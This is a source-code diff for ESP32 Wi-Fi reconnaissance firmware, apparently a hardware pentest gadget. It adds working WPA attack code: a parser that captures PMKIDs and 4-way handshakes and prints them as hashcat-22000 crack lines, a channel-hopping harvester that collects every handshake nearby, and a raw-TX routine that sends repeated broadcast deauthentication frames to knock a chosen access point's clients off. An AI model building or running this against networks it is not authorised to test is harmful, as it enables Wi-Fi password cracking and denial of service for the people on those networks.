@@ -1,6 +1,7 @@
 #include "wifi_recon.h"
 #include "config.h"
 #include "gps.h"
+#include "settings.h"
 
 #include <WiFi.h>
 #include <WiFiClient.h>
@@ -40,6 +41,7 @@ enum class PromiscMode {
 volatile PromiscMode promiscMode = PromiscMode::NONE;
 volatile uint32_t promiscCounter = 0;
 uint8_t sigmonTargetBssid[6];
+volatile bool pmkidFound = false;
 
 String multiSsidSeen[WIFI_SNIFF_MULTISSID_SSID_MAX];
 int multiSsidCount = 0;
@@ -55,6 +57,213 @@ String macToString(const uint8_t* mac) {
   snprintf(buf, sizeof(buf), "%02X:%02X:%02X:%02X:%02X:%02X",
            mac[0], mac[1], mac[2], mac[3], mac[4], mac[5]);
   return String(buf);
+}
+
+// --- #10: route live promiscuous-callback output to the transport that issued the sniff ---
+// The IRAM promiscuousCallback (and pmkidPrintHex) emit through the `Serial` macro, which is
+// redirected to g_pout inside those two functions. g_pout writes straight to the physical
+// Serial by default, so the UART/Flipper host path is byte-identical to before. While a
+// command issued over a NON-Serial transport (the FoxLAB web UI's WebSocket) is running, that
+// command sets g_pSinkToRing and g_pout instead pushes bytes into a lock-free single-producer
+// (callback) / single-consumer (command loop) ring; the command loop drains it to its own
+// `out`. The callback never touches the WebSocket/lwip directly - unsafe from the driver
+// context. Ring overflow drops bytes rather than ever blocking the WiFi driver.
+static Print* const g_physSerial = &Serial;
+#define FOX_PROMISC_RING 8192
+static char g_promiscRing[FOX_PROMISC_RING];
+static volatile uint16_t g_promiscRingHead = 0;
+static volatile uint16_t g_promiscRingTail = 0;
+static volatile bool g_pSinkToRing = false;
+
+static void promiscRingPut(uint8_t c) {
+  uint16_t next = (uint16_t)((g_promiscRingHead + 1) % FOX_PROMISC_RING);
+  if (next == g_promiscRingTail) return;
+  g_promiscRing[g_promiscRingHead] = (char)c;
+  g_promiscRingHead = next;
+}
+
+static void promiscRingDrain(Print& dst) {
+  while (g_promiscRingTail != g_promiscRingHead) {
+    dst.write((uint8_t)g_promiscRing[g_promiscRingTail]);
+    g_promiscRingTail = (uint16_t)((g_promiscRingTail + 1) % FOX_PROMISC_RING);
+  }
+}
+
+class FoxPromiscSink : public Print {
+ public:
+  size_t write(uint8_t c) override {
+    if (g_pSinkToRing) promiscRingPut(c);
+    else Serial.write(c);
+    return 1;
+  }
+  size_t write(const uint8_t* b, size_t n) override {
+    for (size_t i = 0; i < n; i++) write(b[i]);
+    return n;
+  }
+};
+static FoxPromiscSink g_pout;
+
+void pmkidPrintHex(const uint8_t* d, int n) {
+#pragma push_macro("Serial")
+#undef Serial
+#define Serial g_pout
+  static const char hx[] = "0123456789abcdef";
+  for (int i = 0; i < n; i++) {
+    Serial.write(hx[(d[i] >> 4) & 0x0F]);
+    Serial.write(hx[d[i] & 0x0F]);
+  }
+#undef Serial
+#pragma pop_macro("Serial")
+}
+
+bool macEqual(const uint8_t* a, const uint8_t* b);
+
+struct PmkM1Entry {
+  uint8_t sta[6];
+  uint8_t anonce[32];
+  uint8_t replay[8];
+  bool valid;
+};
+#define WIFI_M1_CACHE 8
+PmkM1Entry m1cache[WIFI_M1_CACHE];
+int m1cacheNext = 0;
+
+void pmkidResetCache() {
+  for (int i = 0; i < WIFI_M1_CACHE; i++) m1cache[i].valid = false;
+  m1cacheNext = 0;
+}
+
+void pmkidCacheM1(const uint8_t* sta, const uint8_t* anonce, const uint8_t* replay) {
+  int slot = -1;
+  for (int i = 0; i < WIFI_M1_CACHE; i++)
+    if (m1cache[i].valid && macEqual(m1cache[i].sta, sta)) { slot = i; break; }
+  if (slot < 0)
+    for (int i = 0; i < WIFI_M1_CACHE; i++)
+      if (!m1cache[i].valid) { slot = i; break; }
+  if (slot < 0) slot = (m1cacheNext++) % WIFI_M1_CACHE;
+  memcpy(m1cache[slot].sta, sta, 6);
+  memcpy(m1cache[slot].anonce, anonce, 32);
+  memcpy(m1cache[slot].replay, replay, 8);
+  m1cache[slot].valid = true;
+}
+
+int pmkidResolveApIdx(const uint8_t* ap) {
+  for (int a = 0; a < apCount; a++) if (macEqual(apList[a].bssid, ap)) return a;
+  return -1;
+}
+
+// Flash (NOT IRAM): keep this out of the IRAM_ATTR promiscuousCallback below.
+// The full EAPOL/handshake parse is ~1.6KB of code; inlining it in the callback
+// overflowed iram0_0_seg on the Classic ESP32 (2026-12-04). Safe to call from
+// the callback - it runs in WiFi-task context where the flash cache is live.
+//
+// Emits WPA*01 (hashcat-22000 PMKID) when an AP's M1 carries an RSN PMKID KDE.
+// Many consumer APs (e.g. Belong086D88) send M1 with no key data / no PMKID, so
+// each M1's ANonce is cached and paired with the client's M2 (matched by STA +
+// replay counter) to emit the full 4-way-handshake line WPA*02 - same -m 22000
+// crack. ToDS/FromDS bits pick the AP vs STA address; a 4-way handshake carries
+// both frame directions (confirmed against a live Belong086D88 capture).
+void pmkidHandleFrame(const uint8_t* payload, int len) {
+  if (len < 24) return;
+  uint8_t fc0 = payload[0];
+  if ((fc0 & 0x0C) != 0x08) return;
+  uint8_t fc1 = payload[1];
+  bool toDs = fc1 & 0x01;
+  bool fromDs = fc1 & 0x02;
+  const uint8_t* ap;
+  const uint8_t* sta;
+  if (fromDs && !toDs) { ap = payload + 10; sta = payload + 4; }
+  else if (toDs && !fromDs) { ap = payload + 4; sta = payload + 10; }
+  else { ap = payload + 16; sta = payload + 10; }
+  int offsets[2] = {24, 26};
+  for (int oi = 0; oi < 2; oi++) {
+    int hdrLen = offsets[oi];
+    if (hdrLen + 8 > len) continue;
+    const uint8_t* llc = payload + hdrLen;
+    if (!(llc[0] == 0xAA && llc[1] == 0xAA && llc[2] == 0x03)) continue;
+    if (((uint16_t)((llc[6] << 8) | llc[7])) != 0x888E) continue;
+    const uint8_t* x = payload + hdrLen + 8;
+    int xlen = len - (hdrLen + 8);
+    if (xlen < 99) return;
+    if (x[1] != 0x03) return;
+    uint16_t ki = (uint16_t)((x[5] << 8) | x[6]);
+    bool ack = ki & 0x0080;
+    bool mic = ki & 0x0100;
+    bool sec = ki & 0x0200;
+    const uint8_t* replay = x + 9;
+    const uint8_t* nonce = x + 17;
+    int blen = (int)((x[2] << 8) | x[3]);
+
+    if (ack && !mic) {
+      int kdLen = (int)((x[97] << 8) | x[98]);
+      if (kdLen > 0 && 99 + kdLen <= xlen) {
+        const uint8_t* kd = x + 99;
+        int i = 0;
+        while (i + 2 <= kdLen) {
+          int klen = kd[i + 1];
+          if (kd[i] == 0xDD && klen >= 20 && i + 2 + klen <= kdLen &&
+              kd[i + 2] == 0x00 && kd[i + 3] == 0x0F && kd[i + 4] == 0xAC && kd[i + 5] == 0x04) {
+            const uint8_t* pmkid = kd + i + 6;
+            int apIdx = pmkidResolveApIdx(ap);
+            Serial.print("PMKID:FOUND bssid:"); Serial.println(macToString(ap));
+            if (apIdx < 0 || apList[apIdx].ssid.length() == 0) {
+              Serial.println("PMKID:ssid_unknown (hidden or not in last scan - run WIFISCANAP, then retry)");
+              pmkidFound = true;
+              return;
+            }
+            String essid = apList[apIdx].ssid;
+            Serial.print("WPA*01*");
+            pmkidPrintHex(pmkid, 16); Serial.write('*');
+            pmkidPrintHex(ap, 6); Serial.write('*');
+            pmkidPrintHex(sta, 6); Serial.write('*');
+            pmkidPrintHex((const uint8_t*)essid.c_str(), essid.length());
+            Serial.println();
+            pmkidFound = true;
+            return;
+          }
+          i += 2 + klen;
+        }
+      }
+      pmkidCacheM1(sta, nonce, replay);
+      return;
+    }
+
+    if (mic && !ack && !sec) {
+      int slot = -1;
+      for (int i = 0; i < WIFI_M1_CACHE; i++)
+        if (m1cache[i].valid && macEqual(m1cache[i].sta, sta) &&
+            memcmp(m1cache[i].replay, replay, 8) == 0) { slot = i; break; }
+      if (slot < 0)
+        for (int i = 0; i < WIFI_M1_CACHE; i++)
+          if (m1cache[i].valid && macEqual(m1cache[i].sta, sta)) { slot = i; break; }
+      if (slot < 0) return;
+      int eapolLen = 4 + blen;
+      if (eapolLen < 99 || eapolLen > xlen) return;
+      int apIdx = pmkidResolveApIdx(ap);
+      Serial.print("HANDSHAKE:FOUND bssid:"); Serial.println(macToString(ap));
+      if (apIdx < 0 || apList[apIdx].ssid.length() == 0) {
+        Serial.println("HANDSHAKE:ssid_unknown (hidden or not in last scan - run WIFISCANAP, then retry)");
+        pmkidFound = true;
+        return;
+      }
+      String essid = apList[apIdx].ssid;
+      Serial.print("WPA*02*");
+      pmkidPrintHex(x + 81, 16); Serial.write('*');
+      pmkidPrintHex(ap, 6); Serial.write('*');
+      pmkidPrintHex(sta, 6); Serial.write('*');
+      pmkidPrintHex((const uint8_t*)essid.c_str(), essid.length()); Serial.write('*');
+      pmkidPrintHex(m1cache[slot].anonce, 32); Serial.write('*');
+      for (int i = 0; i < eapolLen; i++) {
+        uint8_t v = (i >= 81 && i < 97) ? 0x00 : x[i];
+        pmkidPrintHex(&v, 1);
+      }
+      Serial.print("*00");
+      Serial.println();
+      pmkidFound = true;
+      return;
+    }
+    return;
+  }
 }
 
 bool macEqual(const uint8_t* a, const uint8_t* b) {
@@ -155,6 +364,9 @@ String extractSsid(const uint8_t* payload, int len, int ieOffset) {
 // its own synchronous loop, not from this callback, so those ARE
 // redirected.
 void IRAM_ATTR promiscuousCallback(void* buf, wifi_promiscuous_pkt_type_t type) {
+#pragma push_macro("Serial")
+#undef Serial
+#define Serial g_pout
   auto* pkt = (wifi_promiscuous_pkt_t*)buf;
   const uint8_t* payload = pkt->payload;
   int len = pkt->rx_ctrl.sig_len;
@@ -267,27 +479,9 @@ void IRAM_ATTR promiscuousCallback(void* buf, wifi_promiscuous_pkt_type_t type) 
       return;
     }
 
-    case PromiscMode::SNIFF_PMKID: {
-      if (len < 24) return;
-      uint8_t fc0 = payload[0];
-      if ((fc0 & 0x0C) != 0x08) return;
-      int offsets[2] = {24, 26};
-      for (int oi = 0; oi < 2; oi++) {
-        int hdrLen = offsets[oi];
-        if (hdrLen + 8 > len) continue;
-        const uint8_t* llc = payload + hdrLen;
-        if (llc[0] == 0xAA && llc[1] == 0xAA && llc[2] == 0x03) {
-          uint16_t etherType = (uint16_t)((llc[6] << 8) | llc[7]);
-          if (etherType == 0x888E) {
-            const uint8_t* bssid = payload + 16;
-            Serial.print("PMKID:possible_eapol_seen bssid:");
-            Serial.println(macToString(bssid));
-            return;
-          }
-        }
-      }
+    case PromiscMode::SNIFF_PMKID:
+      pmkidHandleFrame(payload, len);
       return;
-    }
 
     case PromiscMode::SNIFF_SAE: {
       if (len < 26) return;
@@ -349,6 +543,8 @@ void IRAM_ATTR promiscuousCallback(void* buf, wifi_promiscuous_pkt_type_t type) 
 
     default: return;
   }
+#undef Serial
+#pragma pop_macro("Serial")
 }
 
 void stopPromiscuous() {
@@ -358,7 +554,11 @@ void stopPromiscuous() {
 
 void startPromiscuous(PromiscMode mode) {
   promiscMode = mode;
+  if (mode == PromiscMode::SNIFF_PMKID) pmkidResetCache();
   esp_wifi_set_promiscuous_rx_cb(&promiscuousCallback);
+  wifi_promiscuous_filter_t pfilter = {};
+  pfilter.filter_mask = WIFI_PROMIS_FILTER_MASK_ALL;
+  esp_wifi_set_promiscuous_filter(&pfilter);
   esp_wifi_set_promiscuous(true);
 }
 
@@ -407,7 +607,7 @@ void scanSta(Print& out = Serial) {
 #pragma pop_macro("Serial")
 }
 
-bool runSniff(const String& modeStr, Print& out = Serial) {
+bool runSniff(const String& modeStr, int seconds, Print& out = Serial) {
 #pragma push_macro("Serial")
 #undef Serial
 #define Serial out
@@ -421,10 +621,13 @@ bool runSniff(const String& modeStr, Print& out = Serial) {
   else if (modeStr == "SAE") m = PromiscMode::SNIFF_SAE;
   else return false;
   if (m == PromiscMode::SNIFF_MULTISSID) multiSsidCount = 0;
+  g_pSinkToRing = (&out != g_physSerial);
   startPromiscuous(m);
   unsigned long start = millis();
-  while (millis() - start < (unsigned long)WIFI_SNIFF_SECONDS * 1000UL) delay(10);
+  while (millis() - start < (unsigned long)seconds * 1000UL) { promiscRingDrain(out); delay(10); }
   stopPromiscuous();
+  promiscRingDrain(out);
+  g_pSinkToRing = false;
   Serial.println("SNIFFDONE");
   return true;
 #undef Serial
@@ -626,6 +829,96 @@ int scriptScanApCount() {
   return apCount;
 }
 
+void runPmkid(Print& out, int seconds) {
+#pragma push_macro("Serial")
+#undef Serial
+#define Serial out
+  uint8_t bssid[6]; uint8_t channel; String ssid;
+  if (!getSelectedAp(bssid, &channel, &ssid)) {
+    Serial.println("ERROR:NOAPSELECTED");
+  } else {
+    (void)ssid;
+    pmkidFound = false;
+    esp_wifi_set_channel(channel, WIFI_SECOND_CHAN_NONE);
+    g_pSinkToRing = (&out != g_physSerial);
+    startPromiscuous(PromiscMode::SNIFF_PMKID);
+#ifdef FOX_ENABLE_RAW_TX
+    Serial.println("PMKID:LISTENING deauth-bumping this AP's clients in short bursts (also try toggling a client's WiFi)");
+    const uint8_t bcast[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+    uint8_t deauth[26]; uint16_t seq = 0;
+    unsigned long start = millis(); unsigned long lastBurst = 0;
+    while (millis() - start < (unsigned long)seconds * 1000UL) {
+      if (pmkidFound) break;
+      promiscRingDrain(out);
+      unsigned long now = millis();
+      if (now - lastBurst >= 5000) {
+        lastBurst = now;
+        for (int b = 0; b < 5; b++) {
+          deauth[0] = 0xC0; deauth[1] = 0x00; deauth[2] = 0x00; deauth[3] = 0x00;
+          memcpy(deauth + 4, bcast, 6); memcpy(deauth + 10, bssid, 6); memcpy(deauth + 16, bssid, 6);
+          deauth[22] = (uint8_t)((seq << 4) & 0xFF); deauth[23] = (uint8_t)((seq >> 4) & 0xFF); seq++;
+          deauth[24] = 0x07; deauth[25] = 0x00;
+          esp_wifi_80211_tx(WIFI_IF_STA, deauth, 26, false);
+          delay(2);
+        }
+      }
+      delay(20);
+    }
+#else
+    (void)bssid;
+    Serial.println("PMKID:LISTENING reconnect a client to this AP now (toggle its WiFi)");
+    unsigned long start = millis();
+    while (millis() - start < (unsigned long)seconds * 1000UL) {
+      if (pmkidFound) break;
+      promiscRingDrain(out);
+      delay(20);
+    }
+#endif
+    stopPromiscuous();
+    promiscRingDrain(out);
+    g_pSinkToRing = false;
+    Serial.println(pmkidFound ? "PMKIDDONE:OK" : "PMKIDDONE:NONE");
+  }
+#undef Serial
+#pragma pop_macro("Serial")
+}
+
+// Channel-hopping passive PMKID/handshake harvester (#5). Unlike WIFIPMKID (which locks
+// to one selected AP) this cycles channels 1-13 opportunistically collecting every M1/PMKID
+// and assembled 4-way handshake the band offers while it runs - a background collector.
+// Passive only: never transmits, so it isn't gated behind SETTINGS:ATTACKS.
+void runHarvest(Print& out, int seconds) {
+#pragma push_macro("Serial")
+#undef Serial
+#define Serial out
+  pmkidFound = false;
+  Serial.println("HARVEST:LISTENING hopping channels 1-13 for PMKIDs + handshakes");
+  g_pSinkToRing = (&out != g_physSerial);
+  startPromiscuous(PromiscMode::SNIFF_PMKID);
+  static const uint8_t chans[] = {1,2,3,4,5,6,7,8,9,10,11,12,13};
+  const int nch = (int)(sizeof(chans) / sizeof(chans[0]));
+  int ci = 0;
+  const unsigned long dwellMs = 350;
+  unsigned long start = millis();
+  unsigned long lastHop = 0;
+  while (millis() - start < (unsigned long)seconds * 1000UL) {
+    unsigned long now = millis();
+    if (now - lastHop >= dwellMs) {
+      lastHop = now;
+      esp_wifi_set_channel(chans[ci], WIFI_SECOND_CHAN_NONE);
+      ci = (ci + 1) % nch;
+    }
+    promiscRingDrain(out);
+    delay(10);
+  }
+  stopPromiscuous();
+  promiscRingDrain(out);
+  g_pSinkToRing = false;
+  Serial.println("HARVESTDONE");
+#undef Serial
+#pragma pop_macro("Serial")
+}
+
 bool handleCommand(const String& line, Print& out) {
 #pragma push_macro("Serial")
 #undef Serial
@@ -702,8 +995,17 @@ bool handleCommand(const String& line, Print& out) {
   if (line == "WIFIPCAP") { runPcapCapture(out); return true; }
 
   if (line.startsWith("WIFISNIFF:")) {
-    String mode = line.substring(10); mode.trim(); mode.toUpperCase();
-    if (!runSniff(mode, out)) Serial.println("ERROR:BADMODE");
+    String rest = line.substring(10); rest.trim();
+    int secs = WIFI_SNIFF_SECONDS;
+    int sep = rest.indexOf(':');
+    String mode = rest;
+    if (sep >= 0) {
+      mode = rest.substring(0, sep);
+      long v = rest.substring(sep + 1).toInt();
+      if (v > 0 && v <= 300) secs = (int)v;
+    }
+    mode.trim(); mode.toUpperCase();
+    if (!runSniff(mode, secs, out)) Serial.println("ERROR:BADMODE");
     return true;
   }
 
@@ -744,6 +1046,32 @@ bool handleCommand(const String& line, Print& out) {
   if (line == "WIFIPINGSCAN") { runPingScan(out); return true; }
   if (line == "WIFIARPSCAN") { runArpScan(out); return true; }
   if (line == "WIFIMACTRACK") { runMacTrack(out); return true; }
+  if (line == "WIFIPMKID" || line.startsWith("WIFIPMKID:")) {
+#ifdef FOX_ENABLE_RAW_TX
+    // WIFIPMKID injects broadcast deauths in raw-TX builds, so honour the attacks toggle
+    // like WIFIATTACK:* does. The default (passive) build never transmits, so it isn't gated.
+    if (!FoxSettings::attacksEnabled()) { Serial.println("ERROR:DISABLED"); return true; }
+#endif
+    int secs = WIFI_PMKID_SECONDS;
+    int sep = line.indexOf(':');
+    if (sep >= 0) {
+      long v = line.substring(sep + 1).toInt();
+      if (v > 0 && v <= 300) secs = (int)v;
+    }
+    runPmkid(out, secs);
+    return true;
+  }
+
+  if (line == "WIFIHARVEST" || line.startsWith("WIFIHARVEST:")) {
+    int secs = 60;
+    int sep = line.indexOf(':');
+    if (sep >= 0) {
+      long v = line.substring(sep + 1).toInt();
+      if (v > 0 && v <= 300) secs = (int)v;
+    }
+    runHarvest(out, secs);
+    return true;
+  }
 
   return false;
 #undef Serial
